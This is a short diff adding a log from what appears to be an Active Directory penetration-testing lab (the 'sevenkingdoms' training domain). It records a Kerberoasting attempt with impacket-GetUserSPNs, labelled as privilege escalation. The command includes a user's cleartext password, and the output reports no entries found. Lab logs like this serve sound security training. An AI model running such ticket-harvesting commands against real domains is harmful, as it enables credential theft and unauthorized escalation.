@@ -1,0 +1,9 @@
+# 2026-06-27T06:04:33-10:00
+# phase: 4.3_privilege-escalation
+# tag:   01_kerberoast-sevenkingdoms
+# command: impacket-GetUserSPNs -dc-ip 192.168.56.10 -request -target-domain sevenkingdoms.local north.sevenkingdoms.local/brandon.stark:iseedeadpeople
+---
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[!] KDC IP address and hostname will be ignored because of cross-domain targeting.
+No entries found!
